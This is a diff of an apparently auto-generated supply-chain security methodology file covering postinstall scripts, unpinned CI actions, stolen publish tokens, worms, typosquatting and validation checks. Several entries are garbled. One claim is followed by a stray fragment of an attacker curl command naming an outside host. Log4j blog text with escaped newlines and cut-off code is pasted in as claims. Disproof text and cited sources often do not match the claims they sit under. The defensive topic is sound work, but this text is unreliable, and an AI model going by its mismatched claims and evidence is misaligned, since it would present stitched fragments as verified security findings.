@@ -1,6 +1,6 @@
 # Methodology — Dependency / Supply-Chain Risk
 
-> Derived from 17 verified items. Regenerate with `python -m wks.methodgen --class supply_chain --apply`. Do not hand-edit: this file is a projection of the evidence, and edits are lost on the next cycle.
+> Derived from 34 verified items. Regenerate with `python -m wks.methodgen --class supply_chain --apply`. Do not hand-edit: this file is a projection of the evidence, and edits are lost on the next cycle.
 
 **Surface.** Trust placed in a component, its registry or its build exceeds what was actually verified.
 
@@ -33,6 +33,13 @@ Supply-chain attacks that avoid embedding malicious logic in the primary package
 - *Disproof:* Refuted if no lifecycle script executed during the install - because the install ran with --ignore-scripts, in a mode that suppresses them, or because the script's condition did not match your platform. It is also false if the only effect was a compilation step confined to the package's own build directory. A script whose observed outbound connection is to a registry or CDN the package's own dependency tree legitimately resolves at install time is not exfiltration.
 - *Evidence:* high_confidence — [cwe.mitre.org](https://cwe.mitre.org/data/definitions/506.html); [docs.npmjs.com](https://docs.npmjs.com/cli/v11/using-npm/scripts)
 
+**An unpinned CI action or workflow reference is a demonstrable supply-chain exposure only when two resolutions of the same tag name yield different commit SHAs.**
+
+An unpinned workflow reference like '@v1' or 'main' is mutable: the tag can be moved or deleted by anyone with write access to the upstream repository, so the code your pipeline runs is not fixed by your repository. The demonstration is a resolution diff: resolve the tag twice through git ls-remote with a gap of hours or days and compare the SHAs. Different SHAs for the same tag is the finding. The blast radius is which workflows in which repositories reference the tag and whether each consumer would execute whatever the tag now resolves to on its next run. A tag pinned to a full-length commit SHA is immutable by comparison.
+
+- *Disproof:* The claim is false when both resolutions return the same SHA, which means the ref was stable across the observation window. It is also false if the consumer already pins a full-length commit SHA and merely carries a comment naming a friendly tag. A moved ref that re-points at identical bytes changes nothing; verify the commit before reporting.
+- *Evidence:* high_confidence — [cwe.mitre.org](https://cwe.mitre.org/data/definitions/829.html); [docs.github.com](https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions)
+
 **The payload path itself triggers the Potential Binary Masquerading via Invalid Code Signature and Suspicious URL as argument to Self-Signed Binary endpoint rules, as it mimics Apple naming conventions ( com.apple.* ) but does not match expected signing characteristics.**
 
 -s http://sfrclak.com:8000/6202033 \
@@ -46,6 +53,13 @@ Supply-chain attacks that avoid embedding malicious logic in the primary package
 
 - *Disproof:* Refuted when: the resolved path stays inside the permitted base directory after the platform canonicalises it. Settle it by running the identical request with and without that one control and diffing the response -- if the difference the claim predicts does not appear, the claim is false. Specifically, this is refuted if the behaviour described (“The payload path itself triggers the Potential Binary Masquerading via Invalid C”) does not occur under a test that isolates that control.
 - *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/); [unit42.paloaltonetworks.com](https://unit42.paloaltonetworks.com/detecting-exposed-aws-iam-credentials/)
+
+**A compromised maintainer account publishing malicious versions to a namespace with many dependents propagates with no new vulnerability required.**
+
+Registry publish tokens are bearer credentials for a package namespace. Holding one means the attacker can release a new version that every downstream consumer installs by default, so the blast radius grows with no new attack. The axios operation ESET documented is exactly this: the lead maintainer's compromised credentials were used to publish malicious versions of a library with over 100 million weekly downloads. The signal to hunt is a publish event on the package account that occurred outside the maintainer's normal release window, or a version whose publish timestamp falls inside an incident window. Defensive review should look for provenance binding, publish-time attestation and short token lifetime rather than assuming rotation is immediate.
+
+- *Disproof:* Refuted when the token is scoped to a single immutable version, already revoked, or otherwise unable to publish, no further version can be shipped and propagation does not occur. If the compromised account has no write access to the namespace, the finding reduces to scope hygiene.
+- *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/)
 
 **A stolen package publish token lets an attacker ship further malicious versions, so one credential compromise propagates with no additional vulnerability required.**
 
@@ -66,6 +80,13 @@ ions 2.9.1 and 2.10.0 carry the field, but no FOIS, so the specific allowlist by
 https://github.com/apache/logging-log4j2/discussions/4168) on 1 July 2026 (`MarshalledObject.get()` deserializes with no Log4j filter). That discussion frames the work as 2.x hardening. Issue #4255 later named the same path.\n\n## How the Java deserialization allowlist bypass works\nNone of the pieces here is a bug on its own. The bypass comes from three behaviors in the official `2.26.1` source. Chained together, they let an attacker-controlled object graph deserialize with no filter applied. Here they are in order:\n\n| Step | Component | Behaviour | Why it matters |\n| :---- | :---- | :---- | :---- |\n| 1 | `SerializationUtil.REQUIRED_JAVA_CLASSES` | `java.rmi.MarshalledObject` sits on the allowlist as a Message delegate | The carrier class is permitted by design |\n| 2 | `FilteredObjectInputStream.resolveClass()` | Checks only class descriptors present on the stream it reads | A pa
 
 - *Disproof:* Refuted when: the same behaviour is absent when the single named control in the claim is present, and the control is shown to be present rather than assumed. Settle it by running the identical request with and without that one control and diffing the response -- if the difference the claim predicts does not appear, the claim is false. Specifically, this is refuted if the behaviour described (“Chained together, they let an attacker-controlled object graph deserialize with ”) does not occur under a test that isolates that control.
+- *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/)
+
+**The receiver can still look healthy and fall back to `SimpleMessage(messageString)`.\n\n`MarshalledObject.get()` deserializes `objBytes` on an inner `ObjectInputStream` that is not a `FilteredObjectInputStream`.**
+
+= null) {\n try {\n return marshalledMessage.get();\n } catch (final Exception ex) {\n // ignore me\n }\n }\n return new SimpleMessage(messageString);\n}\n```\n\nSource: [`Log4jLogEvent.java` at `rel/2.26.1`](https://github.com/apache/logging-log4j2/blob/rel/2.26.1/log4j-core/src/main/java/org/apache/logging/log4j/core/impl/Log4jLogEvent.java#L1265-L1274). Any exception from `get()` is processed. The receiver can still look healthy and fall back to `SimpleMessage(messageString)`.\n\n`MarshalledObject.get()` deserializes `objBytes` on an inner `ObjectInputStream` that is not a `FilteredObjectInputStream`. On JDK 9+, `MarshalledObject` can copy the *enclosing* stream's JEP 290 `ObjectInputFilter`. `FilteredObjectInputStream` in 2.26.1 does not call `setObjectInputFilter()`, so that copy is `null` unless something else installed a filter. Discussion #4168 states the same Java 8 / Java 9+ split.\n\nLog4j already has a nested-object path that *re-applies* the filter: `SerializationUtil.writeWrappedObj
+
+- *Disproof:* Refuted when: the same behaviour is absent when the single named control in the claim is present, and the control is shown to be present rather than assumed. Settle it by running the identical request with and without that one control and diffing the response -- if the difference the claim predicts does not appear, the claim is false. Specifically, this is refuted if the behaviour described (“The receiver can still look healthy and fall back to `SimpleMessage(messageStrin”) does not occur under a test that isolates that control.
 - *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/)
 
 **The exception is 2.8.2: there, `TcpSocketServer` and the (log4j-core) `FilteredObjectInputStream` both ship in core, so a stock deployment using the built-in socket server is exposed without any leftover or custom receiver. #4255 bypasses the CVE-2017-5645 fix inside the same release that introduced it.**
@@ -89,12 +110,46 @@ ed in August is a Java deserialization vulnerability in Log4j 2's `FilteredObjec
 - *Disproof:* Refuted when: the payload is rejected when the same check runs with the defensive control ENABLED (a strict allowlist, a normalisation pass, or a WAF rule) rather than disabled. Settle it by running the identical request with and without that one control and diffing the response -- if the difference the claim predicts does not appear, the claim is false. Specifically, this is refuted if the behaviour described (“Apache does not class allowlist bypasses like this one as product vulnerabilitie”) does not occur under a test that isolates that control.
 - *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/)
 
-## Validation
+**Analysis of 10M webpages found 1,748 distinct credentials (14 providers, incl. banks/firmware vendors) across ~10,000 pages, *mostly introduced during dynamic bundling, deployment, or third-party resource inclusion* — not static code — and persisting from a month to years in archives. This supply-chain/bundling vector extends DIGEST's static JS-bundle note with a dynamic, long-lived exposure mechanism.**
 
-_No verified validation items yet._ Derived from evidence only, so this section is empty rather than plausible.
+2026 web-improve research (A2A/OpenCode cross-checked). Title: ID-2. Keys on Doormats — credentials exposed via dynamic bundling / third-party inclusions (2026, 10M pages)
 
+- *Disproof:* ** Scan the live bundle + all third-party inclusions and archived versions for credential patterns and replay each hit. If every hit is a public/publishable key and replay returns the same unauthenticated baseline, no live credential disclosure reproduces.
+- *Evidence:* supported — [ar5iv.labs.arxiv.org](https://ar5iv.labs.arxiv.org/html/2603.12498); [www.nature.com](https://www.nature.com/articles/s41598-026-68075-8_reference.pdf?error=cookies_not_supported&code=c440f38e-f257-459c-9107-976f082dc415)
 
-## 3. False-positive rejection
+**A postinstall/preinstall worm harvests npm/GitHub/cloud tokens, exfiltrates to public `Shai-Hulud` repos, then authenticates as the compromised maintainer and publishes malicious versions of *all* their packages — 500+ packages (Sep 2025), 25,000+ repos / 640 packages in 2.0 (Nov 2025). DIGEST covers postinstall delivery but not autonomous self-propagation.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: SC-1 Shai-Hulud self-propagating npm worm (2025)
+
+- *Disproof:* ** No lifecycle script executes (or tokens are scoped/phishing-resistant MFA prevents publish), and no unauthorized publish event occurs; resolved hashes match the registry.
+- *Evidence:* supported — [unit42.paloaltonetworks.com](https://unit42.paloaltonetworks.com/npm-supply-chain-attack/); [www.cisa.gov](https://www.cisa.gov/news-events/alerts/2025/09/23/widespread-supply-chain-compromise-impacting-npm-ecosystem)
+
+**Attackers build legitimacy then ship a malicious update: `aiocpa` (Nov 2024, legitimate crypto client turned malicious) and `@solana/web3.js` (two trojanized versions stealing secrets). Distinct from typosquatting / stolen-token publish.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: SC-3 Long-game legitimate-then-malicious package update (2024)
+
+- *Disproof:* ** The update's hash matches the maintainer's signed release and no new network/exfiltration code is present versus the prior version; consumers pin to a pre-compromise version.
+- *Evidence:* supported — [blog.trailofbits.com](https://blog.trailofbits.com/2025/09/24/supply-chain-attacks-are-exploiting-our-assumptions/); [www.reversinglabs.com](https://www.reversinglabs.com/blog/crypto-gets-a-target-on-its-back)
+
+## 3. Validation
+
+_How to prove the finding rather than infer it. A technique that cannot be validated must not be reported._
+
+**A supply-chain compromise is confirmed only by a mismatch between the artifact your build or runtime actually resolved and the artifact the upstream registry published for that version, corroborated by an unauthorized publish event on the package account.**
+
+Two independent checks, because either alone produces false positives. Check one, the artifact comparison: for the exact version string your lockfile or deployed image resolved, compare the bytes or the lockfile integrity hash against the hash the registry publishes for that version, and record whether they match. A match means the bytes you ran are the bytes the maintainer published, which eliminates the injected-payload case entirely - you cannot be running trojanized code that the registry does not carry. Check two, the publish event: look for a publish, yank, or token-scope event on the package account that occurred outside the maintainer's normal release window, or a version whose publish timestamp falls inside an incident window. The real axios case shows what corroboration looks like in practice: the lead maintainer's compromised credentials were used to publish malicious versions of a library with over 100 million weekly downloads, the injected code reached affected systems, and it was detected and removed. Both halves of that statement - the publish and the consumer-side injection - are observable. When your hash matches and no anomalous publish exists, the finding is a CVE to patch, and the regression check is to rerun the hash comparison on every build so a future mismatch is caught where it appears rather than inferred from a scan.
+
+- *Disproof:* Refuted when the integrity hash of the resolved artifact matches the registry-published hash for that exact version and no unauthorized publish, yank, or token-scope event exists on the package account; absent either the byte mismatch or the publish-event evidence, the CVE in the scan report is a patchability finding.
+- *Evidence:* high_confidence — [cheatsheetseries.owasp.org](https://cheatsheetseries.owasp.org/cheatsheets/Software_Supply_Chain_Security_Cheat_Sheet.html); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/); [welivesecurity.com](https://www.welivesecurity.com/en/eset-research/eset-apt-activity-report-q4-2025-q1-2026)
+
+**A software supply chain that spans the entire SDLC with a wide range of components requires an SBOM inventory to prove no outdated dependency ships, because each component must be listed with its version before vulnerabilities can be checked.**
+
+Test procedure: record the component list for a build as the baseline, then compare the SBOM against the actual build artifacts and compare the result against a rebuild as the control.  Record the request, the response status, the relevant header or parameter values, and the baseline response for a legitimate caller before and after the probe so the differential is visible. Compare the probe response against the baseline and verify whether the protected behaviour occurred. A component found in the artifact but missing from the SBOM shows the inventory is incomplete.
+
+- *Disproof:* Refuted when the SBOM lists every component in the artifact with versions matching the build, so no outdated dependency can hide outside the inventory. The distinguishing check is the SBOM contents versus the artifact component list.
+- *Evidence:* high_confidence — [cheatsheetseries.owasp.org](https://cheatsheetseries.owasp.org/cheatsheets/Software_Supply_Chain_Security_Cheat_Sheet.html); [docs.github.com](https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions)
+
+## 4. False-positive rejection
 
 _The checks that eliminate the most common non-findings. Run these BEFORE reporting, not after a rejection._
 
@@ -105,7 +160,7 @@ The lookalike: a dependency scan returns a CVE for a package you depend on, the 
 - *Disproof:* Refuted as a compromise claim when the version your build resolved matches the legitimate published release of the package, no unauthorized publish or account-takeover event exists on the registry, and the finding reduces to the CVE identifier in a scan report; refuted as unmaintained-component exposure only when the CVE's fixed version is already present in your lockfile.
 - *Evidence:* high_confidence — [cwe.mitre.org](https://cwe.mitre.org/data/definitions/1104.html); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/); [welivesecurity.com](https://www.welivesecurity.com/en/eset-research/eset-apt-activity-report-q4-2025-q1-2026)
 
-## 4. Known bypasses
+## 5. Known bypasses
 
 _Filters and controls that have defeated the techniques above. Treat these as the reason a naive test fails, not as proof of safety._
 
@@ -116,9 +171,23 @@ Dependency confusion exploits the default behavior of many package managers and 
 - *Disproof:* Refuted when the build explicitly configures the private registry with a scope mapping and the public fallback is disabled, or when the attacker's package name does not collide with any private namespace. If the build never reaches the network for the package name, or the resolution is pinned to a single authoritative source, the bypass does not occur.
 - *Evidence:* high_confidence — [stepsecurity.io](https://www.stepsecurity.io/blog/introducing-deny-list-egress-policies-for-harden-runner); [unit42.paloaltonetworks.com](https://unit42.paloaltonetworks.com/detecting-exposed-aws-iam-credentials/)
 
-## 5. Chaining
+**Typosquatting: a package name one or two characters off from a popular dependency bypasses exact-name allowlisting because resolution is by string match, not semantic equivalence.**
+
+Typosquatting in the supply chain relies on the fact that dependency manifests compare package names as exact strings. A package published as 'lodash' vs 'loadsh' or 'react' vs 'reat' will not be flagged as a typo if the allowlist contains the legitimate name but not the forged one. The attacker only needs to guess the popular name once; the downstream consumer's exact-match lookup silently installs the malicious package. The hunt signal is a dependency manifest containing a package name that is a known popular library with a one-character mutation, especially one that has no corresponding README or release history.
+
+- *Disproof:* Refuted when the dependency scanner compares the requested name against an allowlist that includes semantic variants, or when the package registry rejects the typosquatted name on creation. If the scanner is whitelist-based but compares by fuzzy match, the bypass fails.
+- *Evidence:* high_confidence — [cwe.mitre.org](https://cwe.mitre.org/data/definitions/1357.html); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/)
+
+## 6. Chaining
 
 _How this class escalates when combined with others. Each step is anchored to a promoted item._
+
+**A CI runner or publish credential that leaves its intended environment supplies both the propagation primitive and the delivery stage, so a poisoned artifact reaches hosts by installing itself as an agent rather than by exploiting them.**
+
+The chain here is self-propagating, which is what makes it worth assembling rather than reporting as three findings. The egress half: a CI runner able to reach arbitrary network destinations will hand its credentials to whatever answers, so the trust boundary is the runner's network position, not its repository permissions. The propagation half: a stolen package publish token lets an attacker ship further malicious versions from the compromised account, so one credential yields unbounded downstream delivery rather than a single payload. The delivery half: attacks that avoid embedding malicious logic in the primary payload are hard to spot by content inspection, which is exactly what makes a build-time compromise survive review. What converts all three into impact is the installed agent. Securelist's GPO work is the concrete instance of the delivery stage: rather than deploying an encryptor, the actor abused the victim's Active Directory policy infrastructure, and group policies are processed in a trusted, high-privilege environment, ensuring persistence because endpoint cleanup is not enough to remove them - the remediation plan's first priority is removing the source GPOs, since until that is done endpoint cleanup is ineffective because the next policy refresh re-infects cleaned machines. That is the whole chain in one property: the delivery mechanism re-executes on a schedule you do not control, so host-level remediation cannot outrun it.
+
+- *Disproof:* Refuted if the CI runner's egress is restricted to the registry and no publish token exists on the runner, or if the delivered component is a passive data artifact with no execution hook on install; a compromised credential with no propagation path and no agent behaviour stops at build compromise without host execution.
+- *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/tr/payload-ransomware-via-group-policy/121335/); [welivesecurity.com](https://www.welivesecurity.com/en/eset-research/eset-apt-activity-report-q4-2025-q1-2026)
 
 **Chain: a stolen CI credential to a self-propagating poisoned artifact reaches hosts by installing itself as an agent rather than by exploiting them.**
 
@@ -134,7 +203,7 @@ _No verified impact items yet._ Derived from evidence only, so this section is e
 
 ## Coverage gap
 
-These stages have no verified evidence and are therefore absent above: Preconditions, Validation, Impact.
+These stages have no verified evidence and are therefore absent above: Preconditions, Impact.
 A procedure with a missing validation stage is not safe to act on — it produces findings rather than proofs.
 
 ---
